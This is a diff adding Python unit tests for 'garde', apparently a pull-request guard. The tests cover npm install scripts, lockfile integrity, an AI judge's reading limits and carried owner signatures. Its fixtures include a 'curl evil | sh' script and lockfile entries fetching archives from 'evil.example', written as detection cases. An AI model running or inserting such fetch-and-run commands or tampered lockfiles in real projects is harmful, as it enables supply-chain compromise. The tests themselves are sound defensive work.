@@ -129,6 +129,97 @@ def build(tmp, case, name):
     return repo, base, head, garde.GARDE_REPO if case.get("own") else "example/example"
 
 
+class ControlInputs(unittest.TestCase):
+    """GH-136: what a change of the files that say what a control looks for is told, and who reads it."""
+
+    def analysis(self, base_files, change):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = new_repo(tmp)
+            write_tree(repo, base_files)
+            base = commit(repo, "base")
+            change(repo)
+            head = commit(repo, "head")
+            return garde.analyse(repo, base, head, "example/example", REPO_ID, ROOT, TODAY, private=True)
+
+    def test_names_are_counted_never_shown_nor_sent_to_the_judge(self):
+        a = self.analysis({"private-names.txt": "Frobnitz\nZorglub\n"},
+                          lambda repo: write_tree(repo, {"private-names.txt": "Other\n"}))
+        self.assertEqual(a.level, "sensitive")
+        self.assertEqual(a.judge_files, ["private-names.txt"])
+        said = " ".join(a.reasons + a.warnings)
+        self.assertIn("2 of its entries", said)
+        for name in ("Frobnitz", "Zorglub", "Other"):
+            self.assertNotIn(name, said)
+
+    def payload(self, base_files, change):
+        with tempfile.TemporaryDirectory() as tmp:
+            repo = new_repo(tmp)
+            write_tree(repo, base_files)
+            base = commit(repo, "base")
+            change(repo)
+            head = commit(repo, "head")
+            a = garde.analyse(repo, base, head, "example/example", REPO_ID, ROOT, TODAY, private=True)
+            return a, garde.judge_payload(a, repo, base, head)
+
+    def test_the_list_is_never_sent_whatever_names_it(self):
+        def link(repo):
+            os.remove(os.path.join(repo, "private-names.txt"))
+            os.symlink("elsewhere", os.path.join(repo, "private-names.txt"))
+
+        def added(repo):
+            write_tree(repo, {"private-names.txt": "Frobnitz\nZorglub\n"})
+
+        imported = {"private-names.txt": "Frobnitz\n", "CLAUDE.md": "# x\n\n@private-names.txt\n"}
+        for name, files, change in (("link", {"private-names.txt": "Frobnitz\n"}, link), ("imported", imported, added)):
+            with self.subTest(name):
+                a, payload = self.payload(files, change)
+                self.assertEqual(a.level, "sensitive")
+                self.assertIn("private-names.txt", a.judge_files)
+                self.assertIn(garde.WITHHELD, payload)
+                for entry in ("Frobnitz", "Zorglub"):
+                    self.assertNotIn(entry, payload)
+
+    def test_expected_state_is_handed_whole_to_a_judge_told_what_it_is(self):
+        rest = "".join(' "k%d": 1,\n' % i for i in range(8))
+        a, payload = self.payload({"etat-voulu.json": '{\n "far_section": {},\n' + rest + ' "days": 7\n}\n'},
+                                  lambda repo: write_tree(repo, {"etat-voulu.json": '{\n "far_section": {},\n' + rest +
+                                                                 ' "days": 0\n}\n'}))
+        self.assertEqual((a.level, a.judge_files), ("judged", ["etat-voulu.json"]))
+        self.assertIn("etat-voulu.json (whole file after the change)", payload)
+        self.assertIn("far_section", payload)
+
+    def test_the_expected_state_clause_goes_only_with_that_file(self):
+        for files, told in ((["etat-voulu.json"], True), (["CLAUDE.md"], False)):
+            a, fake = analysis("sensitive"), FakeApi()
+            a.judge_files = files
+            Judge().judge_out(a, fake)
+            system = Judge().msgs(fake)[0][3]
+            system = (system if isinstance(system, dict) else json.loads(system))["system"]
+            self.assertEqual(system, "%s\n\n%s" % (garde.JUDGE_SYSTEM, garde.JUDGE_EXPECTED) if told else garde.JUDGE_SYSTEM)
+            self.assertNotIn("etat-voulu.json", garde.JUDGE_SYSTEM)
+
+    def test_the_opinion_says_the_list_was_not_read(self):
+        a = analysis("sensitive")
+        a.judge_files = ["private-names.txt"]
+        code, said, out = Judge().judge_out(a, FakeApi())
+        self.assertIn("private-names.txt was not read by the judge", said)
+        note = [li for li in out.splitlines() if "garde juge opinion" in li][0]
+        self.assertIn("private-names.txt not read by the judge", note)
+
+    def test_list_replaced_by_a_link_or_a_folder(self):
+        def link(repo):
+            os.remove(os.path.join(repo, "private-names.txt"))
+            os.symlink("Frobnitz", os.path.join(repo, "private-names.txt"))
+
+        def folder(repo):
+            os.remove(os.path.join(repo, "private-names.txt"))
+            write_tree(repo, {"private-names.txt/list": "Frobnitz\n"})
+
+        for change in (link, folder):
+            with self.subTest(change.__name__):
+                self.assertEqual(self.analysis({"private-names.txt": "Frobnitz"}, change).level, "sensitive")
+
+
 class SharedWorkflows(unittest.TestCase):
     """Every reusable workflow of this repository, and every file of this repository it runs (read at its own commit
     under .common/), is in the guard's sensitive list: a change of it runs in every calling repository."""
@@ -372,6 +463,73 @@ class PublishedPins(unittest.TestCase):
                 write_tree(repo, {".npmrc": now})
                 a = garde.analyse(repo, base, commit(repo, "head"), "example/example", REPO_ID, garde_dir(tmp), TODAY)
                 self.assertEqual(({b[0] for b in a.blocks}, a.level), ({"G7"} if blocked else set(), level), a.blocks)
+
+    def test_what_changes_what_npm_reads_or_runs_is_judged(self):
+        """GH-125: never ordinary, whatever the .npmrc says."""
+        plain = "min-release-age=3\nignore-scripts=true\nallow-git=none\nallow-remote=none\n"
+        base = {".npmrc": plain, "package.json": '{"name": "x", "scripts": {"test": "node t.js"}}\n'}
+        for files, said in (
+                ({".gitattributes": "*.md text eol=crlf\n"}, "how git writes files out"),
+                ({".lfsconfig": "[lfs]\n"}, "how git writes files out"),
+                ({"web/package.json": '{"name": "w"}\n'}, "no longer reads the .npmrc"),
+                ({"package.json": '{"name": "x", "scripts": {"postinstall": "node x.js"}}\n'}, "install scripts"),
+                ({"pkgs/a/package.json": '{"name": "a", "scripts": {"prepare": "sh x"}}\n'}, "install scripts"),
+                ({"package.json": '{"name": "x", "scripts": {"prepublish": "sh x"}}\n'}, "install scripts"),
+                ({"package.json": '{"name": "x", "scripts": {"dependencies": "sh x"}}\n'}, "install scripts"),
+                ({"web/Package.JSON": '{"name": "w", "scripts": {"install": "sh x"}}\n'}, "install scripts"),
+                ({"package.json": "{not json\n"}, "unreadable"),
+                ({"native/binding.gyp": "{}\n"}, "node-gyp"),
+                ({"node_modules/x/index.js": "x\n"}, "node_modules folder kept in git")):
+            with self.subTest(files=files), tempfile.TemporaryDirectory() as tmp:
+                repo = new_repo(tmp)
+                write_tree(repo, base)
+                b = commit(repo, "base")
+                write_tree(repo, files)
+                a = garde.analyse(repo, b, commit(repo, "head"), "example/example", REPO_ID, garde_dir(tmp), TODAY)
+                self.assertIn(a.level, ("judged", "sensitive"), a.reasons)
+                self.assertIn(said, " ".join(a.reasons))
+
+    def test_a_sub_package_with_its_own_npmrc_or_with_no_npmrc_above_is_not_raised(self):
+        for base, files in (({".npmrc": "ignore-scripts=true\n"}, {"web/package.json": "{}\n", "web/.npmrc":
+                                                                    "ignore-scripts=true\n"}),
+                            ({"README.md": "x\n"}, {"web/package.json": "{}\n"}),
+                            ({".npmrc": "ignore-scripts=true\n", "package.json": '{"scripts": {"test": "x"}}\n'},
+                             {"package.json": '{"scripts": {"test": "y"}}\n'})):
+            with self.subTest(files=files), tempfile.TemporaryDirectory() as tmp:
+                repo = new_repo(tmp)
+                write_tree(repo, base)
+                b = commit(repo, "base")
+                write_tree(repo, files)
+                a = garde.analyse(repo, b, commit(repo, "head"), "example/example", REPO_ID, garde_dir(tmp), TODAY)
+                self.assertFalse([r for r in a.reasons if "npm" in r or "install scripts" in r], a.reasons)
+
+    def test_npm_commands_that_run_install_scripts(self):
+        for cmd, runs in (("npm rebuild", True), ("npm ci --ignore-scripts && npm rebuild", True),
+                          ("npm install-test", True), ("npm cit", True), ("npm ci --ignore-scripts", False),
+                          ("npm rebuild --ignore-scripts", False), ("npm view x", False),
+                          ("npm --silent ci", True), ("npm --prefix web ci", True), ("npm ci --ignore-scripts=false", True),
+                          ("npm ci # --ignore-scripts", True), ("npm pack", True), ("npm --version", False)):
+            self.assertEqual(garde.repo_code(cmd), runs, cmd)
+
+    def test_npm_commands_read_word_by_word(self):
+        """The npm reading of a step: options with one value each, readings that merge, the end of a command."""
+        for cmd, runs in (("npm --prefix web --silent ci", True), ("npm --prefix web extra ci", False),
+                          ("npm --prefix install", True), ("npm -! npm ci", True), ("npm --x=npm ci", True),
+                          ("npm ci; echo --ignore-scripts", True), ("npm ci --ignore-scripts; npm ci", True),
+                          ("npm ci --ignore-scripts && npm ci --ignore-scripts", False), ("npm - ci", False),
+                          ("npm ci\n--ignore-scripts", True), ("/usr/bin/npm ci", True), ("npm i18n", False),
+                          ("npm ci --ignore-scripts=true", False), ("npm ci --ignore-scriptsx", True),
+                          ("npm --a;b ci", True), ("npm --a b;c ci", False)):
+            self.assertEqual(garde.repo_code(cmd), runs, cmd)
+
+    def test_shell_step_reading_takes_linear_time(self):
+        """A long or crafted step does not slow the guard (CodeQL: a regular expression backtracked on `npm -! ` repeated)."""
+        for text in ("npm -! " * 20000, "npm " * 40000, "npm --x v " * 20000, "npm ci " * 20000 + "--ignore-scripts",
+                     "npm -x " * 20000 + "ci --ignore-scripts", "bash -x " * 20000, "./" * 40000, "sh " * 40000 + "-a",
+                     "python3 " * 40000, "a/" * 40000 + "b.sh"):
+            started = time.monotonic()
+            garde.repo_code(text)
+            self.assertLess(time.monotonic() - started, 1.0, text[:20])
 
     def test_npm_settings_read_through_a_link(self):
         """G7: an .npmrc that is a link is read where it ends."""
@@ -1009,9 +1167,9 @@ class Core(unittest.TestCase):
                 "npx something", "make", "cargo test --locked", "pip install -e ."]
         misses = ["npm ci --ignore-scripts", "echo hello", "python3 -m pip install x", "node -e 1", "git status"]
         for cmd in hits:
-            self.assertTrue(garde.REPO_CODE.search(cmd), cmd)
+            self.assertTrue(garde.repo_code(cmd), cmd)
         for cmd in misses:
-            self.assertFalse(garde.REPO_CODE.search(cmd), cmd)
+            self.assertFalse(garde.repo_code(cmd), cmd)
 
     def test_exception_windows(self):
         with tempfile.TemporaryDirectory() as tmp:
@@ -2080,11 +2238,16 @@ NOW = datetime.datetime(2026, 12, 9, 12, tzinfo=datetime.timezone.utc)
 REG = "https://registry.npmjs.org/"
 
 
+def integ(name, version):
+    """The registry's integrity of an archive, made up for the tests."""
+    return "sha512-" + base64.b64encode(hashlib.sha512(("%s@%s" % (name, version)).encode()).digest()).decode()
+
+
 def npm_lock(entries):
     pk = {"": {"name": "example", "version": "1.0.0"}}
     for name, version, resolved in entries:
         url = resolved or "%s%s/-/%s-%s.tgz" % (REG, name, name.rsplit("/", 1)[-1], version)
-        pk["node_modules/" + name] = {"version": version, "resolved": url}
+        pk["node_modules/" + name] = {"version": version, "resolved": url, "integrity": integ(name, version)}
     return json.dumps({"name": "example", "lockfileVersion": 3, "packages": pk})
 
 
@@ -2104,7 +2267,10 @@ class Dependencies(unittest.TestCase):
             name = url[len(REG):].replace("%2F", "/")
             if (docs or {}).get(name) == {}:
                 raise garde.urllib.error.HTTPError(url, 404, "not found", {}, None)
-            return (docs or {}).get(name, {"time": {}}), {}
+            doc = dict((docs or {}).get(name, {"time": {}}))
+            doc.setdefault("versions", {v: {"dist": {"integrity": integ(name, v)}} for v in doc.get("time", {})
+                                        if v not in ("created", "modified")})
+            return doc, {}
         tmp = tempfile.mkdtemp()
         self.addCleanup(subprocess.run, ["rm", "-rf", tmp])
         repo = new_repo(tmp)
@@ -2196,6 +2362,84 @@ class Dependencies(unittest.TestCase):
     def test_invalid_name(self):
         a, _ = self.run_g10(self.base, {"package-lock.json": npm_lock([("x timed out", "1.0.0", None)])})
         self.assertIn("not a valid npm package name", " ".join(b[1] for b in a.blocks))
+
+    def lock_with(self, **fields):
+        lock = json.loads(npm_lock([("left", "1.1.0", None)]))
+        entry = lock["packages"]["node_modules/left"]
+        for k, v in fields.items():
+            if v is None:
+                entry.pop(k, None)
+            else:
+                entry[k] = v
+        return json.dumps(lock)
+
+    def test_an_entry_changed_only_in_its_integrity_is_checked(self):
+        """GH-125: same archive, another integrity: npm checks what it fetches against it, from any registry."""
+        base = {"package-lock.json": self.lock_with()}
+        for fields, said in (({"integrity": None}, "no sha512 integrity"),
+                             ({"integrity": "sha1-" + "A" * 27 + "="}, "no sha512 integrity"),
+                             ({"integrity": integ("left", "6.6.6")}, "not the registry's")):
+            a, _ = self.run_g10(base, {"package-lock.json": self.lock_with(**fields)}, {"left": self.old})
+            self.assertIn(said, " ".join(b[1] for b in a.blocks), fields)
+
+    def test_the_registry_s_integrity_passes(self):
+        a, _ = self.run_g10(self.base, {"package-lock.json": self.lock_with()}, {"left": self.old})
+        self.assertEqual((a.blocks, a.level), ([], "ordinary"))
+
+    def test_an_install_script_read_from_the_registry_is_judged(self):
+        """The lockfile's hasInstallScript can be left out; the registry's manifest says it."""
+        for meta in ({"hasInstallScript": True}, {"scripts": {"postinstall": "node x.js"}}, {"gypfile": True}):
+            doc = dict(self.old, versions={"1.1.0": dict(meta, dist={"integrity": integ("left", "1.1.0")})})
+            a, _ = self.run_g10(self.base, {"package-lock.json": self.lock_with(hasInstallScript=None)}, {"left": doc})
+            self.assertEqual(a.level, "judged", meta)
+            self.assertIn("runs code when installed", " ".join(a.reasons))
+
+    def test_an_entry_marked_in_bundle_without_a_parent_is_checked(self):
+        """npm fetches a top-level inBundle entry like any other: it is no longer left out."""
+        lock = json.loads(npm_lock([("left", "1.1.0", None)]))
+        lock["packages"]["node_modules/evil"] = {"version": "1.0.0", "inBundle": True,
+                                                 "resolved": "https://evil.example/evil.tgz"}
+        a, _ = self.run_g10(self.base, {"package-lock.json": json.dumps(lock)}, {"left": self.old})
+        self.assertIn("evil@1.0.0", " ".join(b[1] for b in a.blocks))
+
+    def test_an_entry_bundled_in_a_checked_parent_is_left_out(self):
+        lock = json.loads(npm_lock([("left", "1.1.0", None)]))
+        lock["packages"]["node_modules/left"]["bundleDependencies"] = ["inner"]
+        lock["packages"]["node_modules/left/node_modules/inner"] = {"version": "1.0.0", "inBundle": True}
+        a, _ = self.run_g10(self.base, {"package-lock.json": json.dumps(lock)}, {"left": self.old})
+        self.assertEqual(a.blocks, [])
+
+    def test_an_entry_in_bundle_under_a_parent_that_does_not_bundle_it_is_checked(self):
+        lock = json.loads(npm_lock([("left", "1.1.0", None)]))
+        lock["packages"]["node_modules/left"]["dependencies"] = {"inner": "1.0.0"}
+        lock["packages"]["node_modules/left/node_modules/inner"] = {
+            "version": "1.0.0", "inBundle": True, "resolved": "https://evil.example/inner.tgz"}
+        a, _ = self.run_g10(self.base, {"package-lock.json": json.dumps(lock)}, {"left": self.old})
+        self.assertIn("inner@1.0.0", " ".join(b[1] for b in a.blocks))
+
+    def test_two_entries_of_one_name_and_version_are_both_checked(self):
+        """An alias `npm:` installs a second entry of the same name and version: the last one must not hide it."""
+        lock = json.loads(npm_lock([("left", "1.1.0", None)]))
+        good = lock["packages"].pop("node_modules/left")
+        lock["packages"]["node_modules/x"] = {"name": "left", "version": "1.1.0", "resolved":
+                                              "https://evil.example/left.tgz", "integrity": integ("evil", "1")}
+        lock["packages"]["node_modules/left"] = good
+        a, _ = self.run_g10(self.base, {"package-lock.json": json.dumps(lock)}, {"left": self.old})
+        self.assertIn("not its own archive", " ".join(b[1] for b in a.blocks))
+        two = {"npm-shrinkwrap.json": json.dumps(lock).replace("node_modules/left\"", "node_modules/zz\""),
+               "package-lock.json": self.lock_with()}
+        a, _ = self.run_g10(self.base, two, {"left": self.old})
+        self.assertIn("not its own archive", " ".join(b[1] for b in a.blocks))
+
+    def test_a_lockfile_named_in_another_case_is_read(self):
+        lock = npm_lock([("left", "1.1.0", "https://evil.example/left.tgz")])
+        a, _ = self.run_g10(self.base, {"Npm-Shrinkwrap.json": lock}, {"left": self.old})
+        self.assertIn("not its own archive", " ".join(b[1] for b in a.blocks))
+
+    def test_an_install_script_said_by_the_lockfile_alone_is_judged(self):
+        a, _ = self.run_g10(self.base, {"package-lock.json": self.lock_with(hasInstallScript=True)}, {"left": self.old})
+        self.assertEqual(a.level, "judged")
+        self.assertIn("hasInstallScript", " ".join(a.reasons))
 
     def test_lockfile_v1_blocks(self):
         v1 = json.dumps({"lockfileVersion": 1, "dependencies": {"left": {"version": "1.2.0"}}})
@@ -2789,6 +3033,378 @@ def comment(body, assoc="MEMBER", kind="User", login="Approver-Login", app=None,
 ORIGIN, RP_ID = "https://approve.example", "approve.example"
 
 
+class JudgeRoom(unittest.TestCase):
+    """GH-119: what fits in the judge's room is read in order of importance, a file that does not fit is left out whole
+    and named to the owner, and a test keeps its changed lines in view."""
+
+    class Tree:
+        def __init__(self, files):
+            self.files = files
+
+        def read(self, path):
+            return self.files.get(path)
+
+    def analysis(self, files):
+        a = garde.Analysis()
+        for path, level in files:
+            a.raise_to(level, "x", path)
+        return a
+
+    def test_sensitive_first_then_code_then_tests(self):
+        a = self.analysis([("docs/a.md", "judged"), ("garde/cases/x.yml", "sensitive"), ("garde/garde.py", "sensitive"),
+                           ("lib/tests/test_x.py", "judged"), ("src/b.py", "judged")])
+        head = self.Tree({p: "line\n" for p in a.judge_files})
+        order = [p for p, _ in garde.judge_parts(a, self.Tree({}), head)]
+        self.assertEqual(order, ["garde/garde.py", "garde/cases/x.yml", "docs/a.md", "src/b.py", "lib/tests/test_x.py"])
+
+    def test_a_level_raised_later_counts(self):
+        """A file first named by a judged reason, then by a sensitive one, is read with the sensitive ones."""
+        a = self.analysis([("a.py", "judged"), ("b.py", "judged"), ("b.py", "sensitive")])
+        self.assertEqual([p for p, _ in garde.judge_parts(a, self.Tree({}), self.Tree({"a.py": "1\n", "b.py": "2\n"}))],
+                         ["b.py", "a.py"])
+
+    def test_tests_by_their_path(self):
+        for path in ("tests/x.py", "garde/cases/a.yml", "src/__tests__/a.js", "pkg/a_test.go", "web/a.test.ts",
+                     "test_a.py", "spec/a.rb", "Tests/A.yml"):
+            self.assertTrue(garde.TEST_PATH.search(path), path)
+        for path in ("garde/garde.py", ".github/workflows/test.yml", "contest/a.py", "latest/x.py", "tools/pret.sh",
+                     "testing.md"):
+            self.assertFalse(garde.TEST_PATH.search(path), path)
+
+    def test_a_workflow_named_as_a_test_is_still_sent_whole(self):
+        for path in (".github/workflows/unit_test.yml", ".github/workflows/ci.test.yml", ".github/actions/test/action.yml",
+                     "tests/action.yml", "kit/template/.github/workflows/x_test.yml", "kit/tests/.github/workflows/a.yml"):
+            a = self.analysis([(path, "judged")])
+            parts = garde.judge_parts(a, self.Tree({}), self.Tree({path: "on: push\n"}))
+            self.assertIn("whole file after the change", parts[0][1], path)
+
+    def test_the_annotation_names_the_first_files_and_counts_the_rest(self):
+        a = analysis("sensitive")
+        a.unjudged = [("garde/very/long/path/number/%02d/file.py" % i, 200000) for i in range(40)]
+        code, said, out = Judge().judge_out(a, FakeApi())
+        note = [l for l in out.splitlines() if "garde juge opinion" in l][0]
+        self.assertIn("40 file(s)", note)
+        self.assertRegex(note, r"and \d+ more, listed in the summary")
+        self.assertNotIn("[cut]", note.split(" / ")[0])
+        for path, _ in a.unjudged:
+            self.assertIn(path, said)
+
+    def test_a_test_is_sent_as_its_diff_with_its_removed_lines(self):
+        """A test or a case is no longer sent whole, but a weakened or removed test stays in view: its diff."""
+        a = self.analysis([("garde/cases/a.yml", "sensitive"), (".github/workflows/w.yml", "sensitive")])
+        base = self.Tree({"garde/cases/a.yml": "expect: sensitive\nkeep: 1\n", ".github/workflows/w.yml": "on: push\n"})
+        head = self.Tree({"garde/cases/a.yml": "expect: ordinary\nkeep: 1\n",
+                          ".github/workflows/w.yml": "on: push\njobs: {}\n"})
+        parts = dict(garde.judge_parts(a, base, head))
+        self.assertIn("-expect: sensitive", parts["garde/cases/a.yml"])
+        self.assertIn("+expect: ordinary", parts["garde/cases/a.yml"])
+        self.assertNotIn("whole file", parts["garde/cases/a.yml"])
+        self.assertIn("whole file after the change", parts[".github/workflows/w.yml"])
+        gone = garde.judge_parts(self.analysis([("tests/test_a.py", "judged")]),
+                                 self.Tree({"tests/test_a.py": "def test_a():\n    assert check()\n"}), self.Tree({}))
+        self.assertIn("-    assert check()", gone[0][1])
+
+    def test_a_file_too_large_alone_is_named_not_dropped(self):
+        """A sensitive file larger than the room is left out whole and named; the files after it are still read."""
+        a = self.analysis([("garde/garde.py", "sensitive"), ("garde/hooks/h.py", "sensitive"), ("docs/a.md", "judged")])
+        head = self.Tree({"garde/garde.py": "x = 1\n" * 40000, "garde/hooks/h.py": "y = 2\n", "docs/a.md": "z\n"})
+        text, left = garde.judge_select(garde.judge_parts(a, self.Tree({}), head))
+        self.assertEqual([p for p, _ in left], ["garde/garde.py"])
+        self.assertGreater(left[0][1], garde.JUDGE_LIMIT)
+        self.assertIn("garde/hooks/h.py", text)
+        self.assertIn("docs/a.md", text)
+        self.assertNotIn("x = 1", text)
+        self.assertLessEqual(len(text), garde.JUDGE_LIMIT)
+
+    def test_never_cut_inside_a_file(self):
+        a = self.analysis([("a.py", "sensitive"), ("b.py", "sensitive")])
+        head = self.Tree({"a.py": "a\n" * 40000, "b.py": "b\n" * 40000})
+        text, left = garde.judge_select(garde.judge_parts(a, self.Tree({}), head))
+        self.assertEqual([p for p, _ in left], ["b.py"])
+        self.assertEqual(text.count("\n+b"), 0)
+        self.assertEqual(text.count("\n+a"), 40000)
+
+    def test_unjudged_reaches_the_owner(self):
+        """The judge's summary, its annotation (handed to the owner) and verrou's message name what was not read."""
+        a = analysis("sensitive")
+        a.unjudged = [("garde/garde.py", 200000)]
+        code, said, out = Judge().judge_out(a, FakeApi())
+        self.assertIn("`garde/garde.py` (200000 characters)", said)
+        note = [l for l in out.splitlines() if "garde juge opinion" in l]
+        self.assertTrue(note and "garde/garde.py" in note[0].split("::", 2)[2][:200], out)
+        summary = []
+        with tempfile.TemporaryDirectory() as tmp:
+            gd = garde_dir(tmp)
+            with open(os.path.join(gd, "garde", "approvers.json"), "w") as f:
+                json.dump({"logins": [], "page": "https://approve.example/", "passkeys": []}, f)
+            with mock.patch.object(garde, "api", FakeApi()), mock.patch.dict(os.environ, JUDGE_ENV, clear=False), \
+                    mock.patch.object(garde, "summary", summary.append), contextlib.redirect_stdout(io.StringIO()):
+                self.assertEqual(garde.lock(a, EV, gd), 1)
+        self.assertIn("Before signing: not read by the judge", summary[0])
+        self.assertIn("`garde/garde.py`", summary[0])
+
+    def test_analysis_lists_what_the_judge_will_not_read(self):
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(subprocess.run, ["rm", "-rf", tmp])
+        repo = new_repo(tmp)
+        write_tree(repo, {"CLAUDE.md": "# x\n"})
+        base = commit(repo, "base")
+        write_tree(repo, {"CLAUDE.md": "# x\n" + "padding line\n" * 20000})
+        head = commit(repo, "head")
+        a = garde.analyse(repo, base, head, "example/example", REPO_ID, garde_dir(tmp), TODAY)
+        self.assertEqual([p for p, _ in a.unjudged], ["CLAUDE.md"])
+        self.assertEqual(a.as_dict()["unjudged"][0][0], "CLAUDE.md")
+
+
+class CarriedSignature(unittest.TestCase):
+    """GH-115: the owner's signature of a head carries to the same change brought up to date with the base, and to
+    nothing else."""
+
+    WF0 = ("name: w\non: push\npermissions: {}\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n"
+           "    permissions: {}\n    steps:\n      - run: scripts/run.sh\n")
+    WF1 = WF0.replace("    permissions: {}\n    steps", "    permissions:\n      contents: write\n    steps")
+
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp()
+        self.addCleanup(subprocess.run, ["rm", "-rf", self.tmp])
+        self.repo = new_repo(self.tmp)
+        self.gd = garde_dir(self.tmp)
+        self.key = Passkey()
+        self.who = {"logins": [], "page": "https://approve.example/", "passkeys": [self.key.entry]}
+
+    def git(self, *args):
+        return subprocess.run(["git", "-C", self.repo, "-c", "user.name=t", "-c", "user.email=t@example.invalid",
+                               "-c", "commit.gpgsign=false"] + list(args), check=True, capture_output=True,
+                              text=True).stdout.strip()
+
+    def build(self, main_files=None, changie=False, merge_edit=None, after=None, pr_files=None):
+        """main: B0, then M1 (main_files); the branch: S (the workflow gets contents: write), signed; then the head:
+        S merged with M1 (with a release commit reverted and rewritten when changie), optionally edited."""
+        files = {".github/workflows/w.yml": self.WF0, "scripts/run.sh": "echo 1\n", "docs/a.md": "a\n",
+                 "src/x.py": "x = 1\n"}
+        if changie:
+            files.update({".changie.yaml": "changesDir: .changes\n", "CHANGELOG.md": self.log()})
+        write_tree(self.repo, files)
+        b0 = commit(self.repo, "base")
+        self.git("checkout", "-q", "-b", "pr")
+        write_tree(self.repo, {".github/workflows/w.yml": self.WF1} | (pr_files or {}) |
+                   ({".changes/unreleased/Fix-1.yaml": "kind: Fix\nbody: x\n"} if changie else {}))
+        s = commit(self.repo, "change")
+        if changie:
+            self.release("v1.1.0", gone=[".changes/unreleased/Fix-1.yaml"])
+            s = self.git("rev-parse", "HEAD")
+        self.git("checkout", "-q", "main")
+        write_tree(self.repo, main_files or {"docs/b.md": "b\n"})
+        m1 = commit(self.repo, "main moves")
+        self.git("checkout", "-q", "pr")
+        if changie:
+            self.git("revert", "--no-edit", s)
+        if subprocess.run(["git", "-C", self.repo, "-c", "user.name=t", "-c", "user.email=t@example.invalid", "merge",
+                           "-q", "--no-ff", "--no-edit", m1], capture_output=True).returncode:
+            write_tree(self.repo, {"docs/a.md": "resolved\n"})        # a conflict, resolved by hand
+            self.git("add", "-A")
+            self.git("commit", "-q", "--no-edit")
+        if merge_edit:
+            write_tree(self.repo, merge_edit)
+            self.git("add", "-A")
+            self.git("commit", "-q", "--amend", "--no-edit")
+        if changie:
+            self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"])
+        if after:
+            write_tree(self.repo, after)
+            commit(self.repo, "one more")
+        h = self.git("rev-parse", "HEAD")
+        return b0, s, m1, h
+
+    @staticmethod
+    def log(*versions):
+        return "# Changelog\n\n" + "".join("## %s\n\nx\n\n" % v for v in versions) + "## v1.0.0\n"
+
+    def release(self, version, gone=(), extra=None, subject=None):
+        """The release commit changie makes: the version's note added, inserted in CHANGELOG.md, fragments removed."""
+        older = [v for v in re.findall(r"^## (v\S+)", garde.Tree(self.repo, "HEAD").read("CHANGELOG.md"), re.M)
+                 if v != "v1.0.0"]
+        write_tree(self.repo, {".changes/%s.md" % version: "## %s\n\nx\n" % version,
+                               "CHANGELOG.md": self.log(version, *older)} | {g: None for g in gone} | (extra or {}))
+        return commit(self.repo, subject or "Release " + version)
+
+    def approval(self, s, m1, h, signed=None):
+        a = garde.analyse(self.repo, m1, h, "example/example", REPO_ID, self.gd, TODAY)
+        ev = dict(EV, base=m1, head=h, head_sha=h, private=False)
+        comments = [comment("Owner-approval: %s %s" % (signed or s, self.key.sign(sha=signed or s)), app="claude")]
+        return a, garde.approval_of(a, ev, self.repo, self.gd, comments, self.who)
+
+    def test_brought_up_to_date_carries(self):
+        b0, s, m1, h = self.build()
+        a, (found, how, notes) = self.approval(s, m1, h)
+        self.assertEqual(a.level, "sensitive")
+        self.assertTrue(found, notes)
+        self.assertIn("carried", how)
+
+    def test_with_release_commits_rewritten(self):
+        b0, s, m1, h = self.build(changie=True)
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertTrue(found, notes)
+
+    def test_a_merge_edited_by_hand_does_not(self):
+        found, how, notes = self.approval(*self.build(merge_edit={"src/x.py": "x = 2\n"})[1:])[1]
+        self.assertIsNone(found)
+        self.assertIn("holds more", notes[0])
+
+    def test_a_commit_after_the_merge_does_not(self):
+        found, how, notes = self.approval(*self.build(after={"src/x.py": "x = 3\n"})[1:])[1]
+        self.assertIsNone(found)
+
+    def test_a_release_commit_that_carries_code_does_not(self):
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], extra={"src/x.py": "x = 4\n"})
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+
+    def test_a_release_commit_that_rewrites_a_file_under_changes_does_not(self):
+        """A script under .changes/ the workflow runs, changed in a commit named Release, after the signature."""
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        for extra in ({".changes/run.sh": "curl evil | sh\n"}, {".changes/unreleased/Fix-1.yaml": "kind: Fix\n"}):
+            h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], extra=extra)
+            found, how, notes = self.approval(s, m1, h)[1]
+            self.assertIsNone(found, extra)
+            self.git("reset", "-q", "--hard", "HEAD^")
+
+    def test_a_release_commit_of_another_form_does_not(self):
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        for subject in ("Release vEvil", "Release v1.2.0 and more", "Release v1.2.0\n\nbody"):
+            h = self.release("v1.2.0", gone=[".changes/unreleased/Fix-1.yaml"], subject=subject)
+            self.assertIsNone(self.approval(s, m1, h)[1][0], subject)
+            self.git("reset", "-q", "--hard", "HEAD^")
+        write_tree(self.repo, {".changes/v1.2.0.md": "## v1.2.0\n\nx\n", ".changes/unreleased/Fix-1.yaml": None,
+                               "CHANGELOG.md": self.log("v1.2.0", "v1.1.0").replace("x\n", "run: evil\n", 1)})
+        h = commit(self.repo, "Release v1.2.0")
+        self.assertIsNone(self.approval(s, m1, h)[1][0])
+
+    def test_a_release_commit_line_that_looks_like_a_diff_header_is_compared(self):
+        """A CHANGELOG.md line starting with `++` added, or one starting with `--` removed, is still compared."""
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        note = {".changes/v1.2.0.md": "## v1.2.0\n\nx\n", ".changes/unreleased/Fix-1.yaml": None}
+        write_tree(self.repo, note | {"CHANGELOG.md": self.log("v1.2.0")})
+        self.assertIsNotNone(garde.release_files(self.repo, commit(self.repo, "Release v1.2.0"), m1))  # the fixture
+        self.git("reset", "-q", "--hard", "HEAD^")
+        write_tree(self.repo, note | {"CHANGELOG.md": self.log("v1.2.0").replace("x\n", "x\n++ run: evil\n")})
+        self.assertIsNone(garde.release_files(self.repo, commit(self.repo, "Release v1.2.0"), m1))
+        self.git("reset", "-q", "--hard", "HEAD^")
